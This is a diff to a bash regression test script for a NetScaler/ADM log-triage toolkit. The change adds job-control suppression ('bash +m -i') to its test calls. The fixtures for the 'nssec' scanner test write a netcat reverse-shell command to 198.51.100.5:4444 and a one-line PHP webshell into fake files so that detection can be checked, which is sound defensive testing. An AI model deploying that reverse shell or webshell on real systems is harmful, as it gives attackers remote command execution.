@@ -4,6 +4,8 @@
 # Usage: bash ns_dryrun_test.sh [path_to_load_toolkit.sh] [output_report_file]
 # ==============================================================================
 set -u
+set +m
+export _NS_NO_TTY=1
 
 TARGET_LOADER="${1:-$HOME/.ns_toolkit/load_toolkit.sh}"
 REPORT_FILE="${2:-/tmp/ns_dryrun_report.txt}"
@@ -231,7 +233,7 @@ SKIP=0
         local cmd="$3"
         local expect="${4:-}"
         local out rc
-        out=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$workdir' || exit 91; type ${cmd%% *} >/dev/null 2>&1 || exit 88; $cmd" </dev/null 2>&1)
+        out=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$workdir' || exit 91; type ${cmd%% *} >/dev/null 2>&1 || exit 88; $cmd" </dev/null 2>&1)
         rc=$?
         if [ "$rc" -eq 88 ]; then
             echo "[SKIP] [$label] $cmd (command not defined)"
@@ -255,7 +257,7 @@ SKIP=0
     run_case "HELP"   "$CASE_DIR" "nsusage" "RECOMMENDED CASE WORKFLOW"
     run_case "HELP"   "$CASE_DIR" "nsusage workflow" "06_session_rec.txt"
     run_case "HELP"   "$CASE_DIR" "lcsh" "show hardware"
-    if bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; type nstriage_save >/dev/null 2>&1" </dev/null 2>/dev/null; then
+    if bash +m -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; type nstriage_save >/dev/null 2>&1" </dev/null 2>/dev/null; then
         echo "[FAIL] [REMOVED] nstriage_save still defined!"
         FAIL=$((FAIL + 1))
     else
@@ -382,7 +384,7 @@ EOF
     echo "console" > "$SP_ADM/var/mps/log/admsysinfo_console.log"
     printf "ip\n10.1.1.1\n" > "$SP_ADM/var/mps/mpsdb/ns.csv"
 
-    out_hmpx=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$H_MPX' && nstriage -q" </dev/null 2>&1)
+    out_hmpx=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$H_MPX' && nstriage -q" </dev/null 2>&1)
     if echo "$out_hmpx" | grep -q "MPX Hardware / IPMI / PSU / SMART anomaly"; then
         echo "[FAIL] [ADV-MPX-IPMI] Healthy MPX triggered false [CRITICAL] IPMI alert!"
         FAIL=$((FAIL + 1))
@@ -391,7 +393,7 @@ EOF
         PASS=$((PASS + 1))
     fi
 
-    out_hsdx=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$H_SDX' && nstriage -q" </dev/null 2>&1)
+    out_hsdx=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$H_SDX' && nstriage -q" </dev/null 2>&1)
     if echo "$out_hsdx" | grep -qE "is_xen_reachable=false|xen_health_\*\.csv degraded|SDX IPMI hardware sensor"; then
         echo "[FAIL] [ADV-SDX-HEALTHY] Healthy SDX triggered false [CRITICAL] alert!"
         FAIL=$((FAIL + 1))
@@ -400,7 +402,7 @@ EOF
         PASS=$((PASS + 1))
     fi
 
-    bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$H_MPX' && nsdiff -q >/dev/null" </dev/null 2>/dev/null
+    bash +m -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$H_MPX' && nsdiff -q >/dev/null" </dev/null 2>/dev/null
     if [ $? -eq 2 ]; then
         echo "[PASS] [ADV-NSDIFF-PARAM] nsdiff -q flagged real unsaved parameter change (rc=2)."
         PASS=$((PASS + 1))
@@ -409,7 +411,7 @@ EOF
         FAIL=$((FAIL + 1))
     fi
 
-    out_cert=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$H_MPX' && nscerts" </dev/null 2>&1)
+    out_cert=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$H_MPX' && nscerts" </dev/null 2>&1)
     if echo "$out_cert" | grep -q "\[EXPIRED\]"; then
         echo "[FAIL] [ADV-NSCERTS-DONE] nscerts bled past unindented Done into later section!"
         FAIL=$((FAIL + 1))
@@ -418,7 +420,7 @@ EOF
         PASS=$((PASS + 1))
     fi
 
-    out_tz=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$H_MPX' && nsctx >/dev/null && cd '$ADV_DIR' && nsmatch" </dev/null 2>&1)
+    out_tz=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$H_MPX' && nsctx >/dev/null && cd '$ADV_DIR' && nsmatch" </dev/null 2>&1)
     if echo "$out_tz" | grep -A 1 "NetScaler_ADM_Agent_cloud_10.20.1.50" | grep -q "showcmds.txt"; then
         echo "[FAIL] [ADV-NSMATCH-TZ] ADC showcmds.txt TZ leaked onto Agent bundle!"
         FAIL=$((FAIL + 1))
@@ -427,7 +429,7 @@ EOF
         PASS=$((PASS + 1))
     fi
 
-    sp_type=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; _ns_detect_type '$SP_ADM'" </dev/null 2>/dev/null | tail -n 1)
+    sp_type=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; _ns_detect_type '$SP_ADM'" </dev/null 2>/dev/null | tail -n 1)
     if [ "$sp_type" = "ADM" ]; then
         echo "[PASS] [ADV-SPACES-GLOB] Path with spaces detected cleanly as ADM."
         PASS=$((PASS + 1))
@@ -436,7 +438,7 @@ EOF
         FAIL=$((FAIL + 1))
     fi
 
-    out_blx=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$H_BLX' && nstriage -q" </dev/null 2>&1)
+    out_blx=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$H_BLX' && nstriage -q" </dev/null 2>&1)
     if echo "$out_blx" | grep -q "Low BLX Linux host RAM (2048 MiB)"; then
         echo "[PASS] [ADV-BLX-KIB] BLX KiB Mem (2097152 KiB -> 2048 MiB) flagged low RAM."
         PASS=$((PASS + 1))
@@ -445,7 +447,7 @@ EOF
         FAIL=$((FAIL + 1))
     fi
 
-    bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$ADV_DIR' && nsdeep -a -q" </dev/null >/dev/null 2>&1
+    bash +m -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$ADV_DIR' && nsdeep -a -q" </dev/null >/dev/null 2>&1
     if [ -f "$ADV_DIR/customer_alpha_triage/customer_alpha_00_cross_bundle_match.txt" ] && [ -d "$ADV_DIR/customer_alpha_triage/Console-10.20.1.40-25Dec2026" ] && [ -d "$ADV_DIR/customer_alpha_triage/Agent-10.20.1.50-25Dec2026_10_00_00" ]; then
         echo "[PASS] [ADV-NONNUMERIC-ROUTE] Non-numeric case root routed all nodes + 00_cross_bundle_match.txt into customer_alpha_triage/."
         PASS=$((PASS + 1))
@@ -474,7 +476,7 @@ EOF
         FAIL=$((FAIL + 1))
     fi
 
-    pipe_cnt=$(bash -i -c "unset _NS_REC_ACTIVE; _NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; seq 1 600 | _nspage" </dev/null 2>/dev/null | wc -l | tr -d ' ')
+    pipe_cnt=$(bash +m -i -c "unset _NS_REC_ACTIVE; _NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; seq 1 600 | _nspage" </dev/null 2>/dev/null | wc -l | tr -d ' ')
     if [ "$pipe_cnt" = "600" ]; then
         echo "[PASS] [ADV-NSPAGE-PIPE] _nspage bypassed less on piped 600-line non-TTY output."
         PASS=$((PASS + 1))
@@ -483,7 +485,7 @@ EOF
         FAIL=$((FAIL + 1))
     fi
 
-    leaked=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; nsusage workflow >/dev/null; cd '$H_MPX' && nstriage -q >/dev/null && nscerts >/dev/null && nsdiff -q >/dev/null; for fn in _step _inv_add _log_dedup_section _nsu_workflow _nsdiff_classify _show_chain_and_bindings _nsmatch_render; do type \$fn >/dev/null 2>&1 && echo \$fn; done" </dev/null 2>/dev/null)
+    leaked=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; nsusage workflow >/dev/null; cd '$H_MPX' && nstriage -q >/dev/null && nscerts >/dev/null && nsdiff -q >/dev/null; for fn in _step _inv_add _log_dedup_section _nsu_workflow _nsdiff_classify _show_chain_and_bindings _nsmatch_render; do type \$fn >/dev/null 2>&1 && echo \$fn; done" </dev/null 2>/dev/null)
     if [ -z "$leaked" ]; then
         echo "[PASS] [ADV-NO-LEAK] Zero inner helper functions leaked into global interactive shell."
         PASS=$((PASS + 1))
@@ -508,7 +510,7 @@ EOF
         printf 'Dec 24 11:59:%02d ns httpd: [12] User admin - ADM_User CONSOLE_ONPREM_SERVER - Remote_ip 203.199.56.2 - Method GET - Status "Success"\n' "$k" >> "$SN_NEW/var/log/nitro.log"
     done
 
-    out_sn=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$SN_DIR' && nsmatch" </dev/null 2>&1)
+    out_sn=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$SN_DIR' && nsmatch" </dev/null 2>&1)
     if echo "$out_sn" | grep -q "Same-Node Snapshots" && echo "$out_sn" | grep -q "NS14.1 Build 73.49 -> NS14.1 Build 73.66" && ! echo "$out_sn" | grep -q "Console & Agent Side"; then
         echo "[PASS] [ADV-NSMATCH-PAIR] nsmatch detected Same-Node Snapshots, highlighted firmware jump & skipped empty MPS block."
         PASS=$((PASS + 1))
@@ -547,7 +549,7 @@ EOF
     big_pad=$(printf 'A%.0s' $(seq 1 1200))
     printf '19 Oct 26 05:28:00.111 [Error] Big payload: %s\n' "$big_pad" >> "$CON_ADV/var/mps/log/mps_inventory.log"
 
-    out_dedup=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cat '$CON_ADV/var/mps/log/mps_inventory.log' | _ns_smart_dedup 5000 500" </dev/null 2>&1)
+    out_dedup=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cat '$CON_ADV/var/mps/log/mps_inventory.log' | _ns_smart_dedup 5000 500" </dev/null 2>&1)
     if echo "$out_dedup" | grep -q "\[     2 hits\] (19 Oct 26 05:26:23 -> 19 Oct 26 05:27:24)" && echo "$out_dedup" | grep -q "\[truncated from "; then
         echo "[PASS] [ADV-CON-DEDUP] DD Mon YY + [#PID] collapsed cleanly & oversized line truncated."
         PASS=$((PASS + 1))
@@ -556,7 +558,7 @@ EOF
         FAIL=$((FAIL + 1))
     fi
 
-    out_ct=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$CON_ADV' && nstriage -q" </dev/null 2>&1)
+    out_ct=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$CON_ADV' && nstriage -q" </dev/null 2>&1)
     if ! echo "$out_ct" | grep -q "PostgreSQL/PGXL FATAL/corruption" && ! echo "$out_ct" | grep -q "debugger_on_panic" && ! echo "$out_ct" | grep -q "\[WARNING\].*Telemetry:" && echo "$out_ct" | grep -q "\[TELEMETRY\] FAILING"; then
         echo "[PASS] [ADV-CON-TRIAGE] Zero false DB CRITICAL on healthy tables/postmaster.pid, no debugger_on_panic & single [TELEMETRY] line."
         PASS=$((PASS + 1))
@@ -565,7 +567,7 @@ EOF
         FAIL=$((FAIL + 1))
     fi
 
-    out_mh=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$CON_ADV' && mpshealth" </dev/null 2>&1)
+    out_mh=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$CON_ADV' && mpshealth" </dev/null 2>&1)
     if echo "$out_mh" | grep -q "Postgres idle backends: 2" && echo "$out_mh" | grep -q "mas_inventory" && echo "$out_mh" | grep -A 3 "Total DB Size: 84 GB" | grep -q "af_huge size: 52 GB"; then
         echo "[PASS] [ADV-CON-HEALTH] mpshealth sorted PG disk_usage.txt descending & collapsed idle postgres backends."
         PASS=$((PASS + 1))
@@ -574,7 +576,7 @@ EOF
         FAIL=$((FAIL + 1))
     fi
 
-    out_ml=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$CON_ADV' && mpslic" </dev/null 2>&1)
+    out_ml=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$CON_ADV' && mpslic" </dev/null 2>&1)
     if echo "$out_ml" | grep -q "10.1.1.1" && ! echo "$out_ml" | grep -q "SUPER_LONG_JWT_SECRET_BLOB"; then
         echo "[PASS] [ADV-CON-LIC] mpslic formatted las_license_device.csv cleanly without raw JWT blob."
         PASS=$((PASS + 1))
@@ -583,7 +585,7 @@ EOF
         FAIL=$((FAIL + 1))
     fi
 
-    out_mc=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$CON_ADV' && mpscve" </dev/null 2>&1)
+    out_mc=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$CON_ADV' && mpscve" </dev/null 2>&1)
     if echo "$out_mc" | grep -q "NS14.1-74.34" && ! echo "$out_mc" | grep -q "SECRET_PASS_123"; then
         echo "[PASS] [ADV-CON-CVE] mpscve extracted ns.csv IP/version cleanly without exposing password."
         PASS=$((PASS + 1))
@@ -592,7 +594,7 @@ EOF
         FAIL=$((FAIL + 1))
     fi
 
-    out_nb=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$CON_ADV' && nsboot" </dev/null 2>&1)
+    out_nb=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$CON_ADV' && nsboot" </dev/null 2>&1)
     if ! echo "$out_nb" | grep -qE "debugger_on_panic|initmas:"; then
         echo "[PASS] [ADV-CON-BOOT] nsboot excluded benign debugger_on_panic & initmas reboot wrapper noise."
         PASS=$((PASS + 1))
@@ -608,7 +610,7 @@ EOF
     echo "-- sql" > "$TV_OK_DIR/var/mps/adm_db_schema_dump.sql"
     echo "tok123" > "$TV_OK_DIR/var/mps/nstelemetry/telemetry_execution_token.txt"
     printf '19 Nov 26 10:00:00.407 [Debug] GraphQL 200 OK\nNITRORESP : { "errorcode": 0, "message": "Done", "severity": "NONE" }\n' > "$TV_OK_DIR/var/mps/log/nstelemetry.log"
-    out_tv=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$TV_OK_DIR' && nstriage -q" </dev/null 2>&1)
+    out_tv=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$TV_OK_DIR' && nstriage -q" </dev/null 2>&1)
     if echo "$out_tv" | grep -q "\[TELEMETRY\] OK"; then
         echo "[PASS] [ADV-TV-NOFALSE] _ns_telemetry_verdict returned OK on .407 ms [Debug] + healthy NITRORESP."
         PASS=$((PASS + 1))
@@ -636,7 +638,7 @@ EOF
     echo "sh: /mps/db_table_size: not found" > "$NO_PG_AGT/shell/disk_usage.txt"
     printf '2026-12-26 10:00:00 [INFO] CPU=12.4%% RAM=44.1%% health ok\n2026-12-26 10:05:00 [ERROR] self-heal restart triggered\n' > "$NO_PG_AGT/var/mps/log/agent_self_healing.log"
 
-    out_nopg=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$NO_PG_AGT' && mpshealth" </dev/null 2>&1)
+    out_nopg=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$NO_PG_AGT' && mpshealth" </dev/null 2>&1)
     if ! echo "$out_nopg" | grep -q "integer expression expected" && echo "$out_nopg" | grep -q "N/A (not collected"; then
         echo "[PASS] [ADV-AGT-INT-DU] mpshealth produced zero integer errors & cleanly handled missing db_table_size."
         PASS=$((PASS + 1))
@@ -651,7 +653,7 @@ EOF
     echo "a" > "$DUP_DIR/ns.log"
     echo "b" > "$DUP_DIR/ns.log.0"
     echo "b" | gzip -c > "$DUP_DIR/ns.log.0.gz"
-    rot_cnt=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; _ns_list_rotated_logs '$DUP_DIR' 'ns.log' 5 | wc -l | tr -d ' '" </dev/null 2>/dev/null)
+    rot_cnt=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; _ns_list_rotated_logs '$DUP_DIR' 'ns.log' 5 | wc -l | tr -d ' '" </dev/null 2>/dev/null)
     if [ "$rot_cnt" = "2" ]; then
         echo "[PASS] [ADV-ROT-NODUP] _ns_list_rotated_logs skipped ns.log.0.gz when ns.log.0 existed (count=2)."
         PASS=$((PASS + 1))
@@ -666,7 +668,7 @@ EOF
     printf "#NS14.1 Build 66.62\nset ns config -IPAddress 10.40.1.10\n" > "$SAV_OK/nsconfig/ns.conf"
     printf "#NS14.1 Build 66.62\nset ns config -IPAddress 10.40.1.10\nset ssl parameter -defaultProfile ENABLED\n" > "$SAV_OK/shell/ns_running_config.conf"
     printf "exec: show ns info\n    Last Config Changed Time: Fri Dec 25 18:32:25 2026\n    Last Config Saved Time: Fri Dec 25 18:32:26 2026\n" > "$SAV_OK/shell/showcmds.txt"
-    bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$SAV_OK' && nsdiff -q >/dev/null" </dev/null 2>/dev/null
+    bash +m -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$SAV_OK' && nsdiff -q >/dev/null" </dev/null 2>/dev/null
     if [ $? -eq 0 ]; then
         echo "[PASS] [ADV-NSDIFF-SAVEDGT] nsdiff -q treated Saved (18:32:26) >= Changed (18:32:25) as OK (rc=0)."
         PASS=$((PASS + 1))
@@ -676,7 +678,7 @@ EOF
     fi
 
     # Assert 24: nssec v2 whitelists gunicorn/mastools_monit.sh AND catches real reverse shell + webshell
-    out_sec_clean=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$NO_PG_AGT' && nssec" </dev/null 2>&1)
+    out_sec_clean=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$NO_PG_AGT' && nssec" </dev/null 2>&1)
     if echo "$out_sec_clean" | grep -q "NSSEC VERDICT: ALL CLEAR" && ! echo "$out_sec_clean" | grep -q "gunicorn"; then
         echo "[PASS] [ADV-NSSEC-WL] nssec v2 whitelisted gunicorn & mastools_monit.sh cleanly."
         PASS=$((PASS + 1))
@@ -691,7 +693,7 @@ EOF
     echo "#NS14.1 Build 66.62" > "$IOC_ADC/nsconfig/ns.conf"
     echo "root 999 0.0 0.1 nc -e /bin/sh 198.51.100.5 4444" > "$IOC_ADC/shell/ps-aluxHwr.out"
     echo "<?php system(\$_GET['c']); ?>" > "$IOC_ADC/netscaler/logon/LogonPoint/shell.php"
-    out_sec_ioc=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$IOC_ADC' && nssec" </dev/null 2>&1)
+    out_sec_ioc=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$IOC_ADC' && nssec" </dev/null 2>&1)
     if echo "$out_sec_ioc" | grep -q "NSSEC VERDICT: REVIEW REQUIRED" && echo "$out_sec_ioc" | grep -q "nc -e" && echo "$out_sec_ioc" | grep -q "shell.php"; then
         echo "[PASS] [ADV-NSSEC-IOC] nssec v2 caught real reverse shell (nc -e) & LogonPoint webshell (shell.php)."
         PASS=$((PASS + 1))
@@ -703,7 +705,7 @@ EOF
     # Assert 26: Monitor Flaps ignores ns_cleanup & telemetry_orchestrator.py in notice.log
     echo "Dec 26 10:00:00 ns ns_cleanup: service cleanup UP" > "$SAV_OK/var/log/notice.log"
     echo "Dec 26 10:01:00 ns telemetry_orchestrator.py: monitor DOWN" >> "$SAV_OK/var/log/notice.log"
-    out_mon_clean=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$SAV_OK' && nstriage -q" </dev/null 2>&1)
+    out_mon_clean=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$SAV_OK' && nstriage -q" </dev/null 2>&1)
     if ! echo "$out_mon_clean" | grep -qE "ns_cleanup|telemetry_orchestrator"; then
         echo "[PASS] [ADV-MON-TIGHT] nstriage Monitor Flaps excluded ns_cleanup & telemetry_orchestrator.py."
         PASS=$((PASS + 1))
@@ -713,7 +715,7 @@ EOF
     fi
 
     # Assert 27: agent_self_healing.log excludes [INFO] CPU/RAM spam in nsdeep 04_recent_logs
-    bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$NO_PG_AGT' && nsdeep -q" </dev/null >/dev/null 2>&1
+    bash +m -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$NO_PG_AGT' && nsdeep -q" </dev/null >/dev/null 2>&1
     ash_log04=$(find "$TMP_BASE/nopg_case" -name "*_04_recent_logs.txt" 2>/dev/null | head -n 1)
     if [ -s "$ash_log04" ] && grep -q "self-heal restart triggered" "$ash_log04" && ! grep -q "CPU=12.4%" "$ash_log04"; then
         echo "[PASS] [ADV-ASH-NOINFO] agent_self_healing.log excluded [INFO] CPU/RAM spam & kept [ERROR]."
@@ -736,7 +738,7 @@ EOF
     echo -e "\n=== [PHASE 10: v3.1 PRODUCTION BUGS, QOL & BACKUP/NSCONF REGRESSION SUITE] ==="
 
     # Assert 29: Option D Banner + Rotating Sassy Quote renders cleanly without errors
-    b_out=$(bash -i -c "unset _NS_QUIET_LOAD _NS_REC_ACTIVE; source '$TARGET_LOADER'" </dev/null 2>&1)
+    b_out=$(bash +m -i -c "unset _NS_QUIET_LOAD _NS_REC_ACTIVE; source '$TARGET_LOADER'" </dev/null 2>&1)
     if echo "$b_out" | grep -q "by Brahma Datt" && echo "$b_out" | grep -q '  > "' && echo "$b_out" | grep -q "v3.6-modular"; then
         echo "[PASS] [V31-BANNER] Option D banner & rotating sassy quote rendered cleanly."
         PASS=$((PASS + 1))
@@ -756,8 +758,8 @@ EOF
     printf "PS1_Fault | 0x0 | discrete | ok\n" > "$D0_ONLY/ipmitool-sensor-list.txt"
     printf "#NS14.1 Build 66.62\nset ns config -IPAddress 10.50.1.10 -netmask 255.255.255.0\n" > "$D0_ADC/nsconfig/ns.conf"
 
-    d0_disc=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$DOM0_CASE' && _ns_discover_bundles '.'" </dev/null 2>/dev/null)
-    d0_root=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$D0_ONLY' && nsctx" </dev/null 2>&1)
+    d0_disc=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$DOM0_CASE' && _ns_discover_bundles '.'" </dev/null 2>/dev/null)
+    d0_root=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$D0_ONLY' && nsctx" </dev/null 2>&1)
     if echo "$d0_disc" | grep -q "SDX|./bug-report-20261226120000" && echo "$d0_disc" | grep -q "ADC|./collector_P_10.50.1.10" && echo "$d0_root" | grep -q "\[Root\].*bug-report-20261226120000"; then
         echo "[PASS] [V31-DOM0-NOHIJACK] Standalone bug-report-* stayed isolated & did NOT hijack numeric case root."
         PASS=$((PASS + 1))
@@ -766,7 +768,7 @@ EOF
         FAIL=$((FAIL + 1))
     fi
 
-    d0_tri=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$D0_ONLY' && nstriage -q" </dev/null 2>&1)
+    d0_tri=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$D0_ONLY' && nstriage -q" </dev/null 2>&1)
     if echo "$d0_tri" | grep -q "SDX Dom0 disk partition >=90% full" && echo "$d0_tri" | grep -q "curtime.out" && ! echo "$d0_tri" | grep -q "SDX IPMI hardware sensor"; then
         echo "[PASS] [V31-DOM0-DF-TZ-IPMI] Dom0 /dev/sda1 97% fired [CRITICAL], curtime.out parsed & healthy PS1_Fault sensor stayed clean."
         PASS=$((PASS + 1))
@@ -785,7 +787,7 @@ SMART overall-health self-assessment test result: PASSED
 198 Offline_Uncorrectable   0x0030   100   100   000    Old_age   Offline      -       0
 EOF
     printf "PS1_Fault | 0x0 | discrete | ok\nFan_Fail_1 | 4200 | RPM | ok\n" > "$SMART_DIR/shell/ipmitool_sensor_list.out"
-    out_sm_ok=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$SMART_DIR' && nstriage -q" </dev/null 2>&1)
+    out_sm_ok=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$SMART_DIR' && nstriage -q" </dev/null 2>&1)
     if ! echo "$out_sm_ok" | grep -q "MPX Hardware / IPMI / PSU / SMART anomaly"; then
         echo "[PASS] [V31-SMART-IPMI-OK] Healthy smartctl (RAW=0) & PS1_Fault/Fan_Fail_1 sensors produced zero false alerts."
         PASS=$((PASS + 1))
@@ -797,7 +799,7 @@ EOF
     # Assert 33: Faulty SMART (Reallocated_Sector_Ct RAW=12) DOES trigger [CRITICAL]
     sed -i.bak 's/Reallocated_Sector_Ct.*0$/Reallocated_Sector_Ct   0x0033   090   090   010    Pre-fail  Always       -       12/' "$SMART_DIR/shell/smartctl_ada0.out" 2>/dev/null || true
     rm -f "$SMART_DIR/shell/smartctl_ada0.out.bak"
-    out_sm_bad=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$SMART_DIR' && nstriage -q" </dev/null 2>&1)
+    out_sm_bad=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$SMART_DIR' && nstriage -q" </dev/null 2>&1)
     if echo "$out_sm_bad" | grep -q "MPX Hardware / IPMI / PSU / SMART anomaly" && echo "$out_sm_bad" | grep -q "RAW=12"; then
         echo "[PASS] [V31-SMART-REAL-FAULT] Faulty SMART (Reallocated_Sector_Ct RAW=12) cleanly flagged [CRITICAL]."
         PASS=$((PASS + 1))
@@ -809,7 +811,7 @@ EOF
     # Assert 34: Multi-file nssec counters (ns.log + ns.log.0) sum Citrix Bleed + AppFW + Bot accurately
     printf "Dec 26 12:00:00 ns /oauth/idp/.well-known/openid-configuration\nDec 26 12:00:01 ns APPFW_SQL BLOCKED\nDec 26 12:00:02 ns BOT_SIG_BLOCKED\n" > "$SMART_DIR/var/log/ns.log"
     printf "Dec 26 11:00:00 ns /oauth/idp/.well-known/openid-configuration\nDec 26 11:00:01 ns APPFW_XSS BLOCKED\nDec 26 11:00:02 ns BOT_SIG_BLOCKED\n" > "$SMART_DIR/var/log/ns.log.0"
-    out_sec_mf=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$SMART_DIR' && nssec" </dev/null 2>&1)
+    out_sec_mf=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$SMART_DIR' && nssec" </dev/null 2>&1)
     if echo "$out_sec_mf" | grep -q "openid-configuration hits: 2" && echo "$out_sec_mf" | grep -q "AppFW blocks: 2 | Bot blocks: 2" && echo "$out_sec_mf" | grep -q "NSSEC VERDICT: REVIEW REQUIRED"; then
         echo "[PASS] [V31-NSSEC-MULTIFILE] nssec multi-file ns.log* summed Bleed=2, AppFW=2, Bot=2 accurately."
         PASS=$((PASS + 1))
@@ -834,8 +836,8 @@ add lb vserver vs_v6 SSL 2001:db8::10 443
 bind lb vserver vs_v6 svc_v6
 add gslb vserver gslb_app SSL
 EOF
-    out_qips=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$Q_ADC' && nsips 'Prod Portal'" </dev/null 2>&1)
-    out_v6=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$Q_ADC' && nsips -w vs_v6" </dev/null 2>&1)
+    out_qips=$(bash +m -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$Q_ADC' && nsips 'Prod Portal'" </dev/null 2>&1)
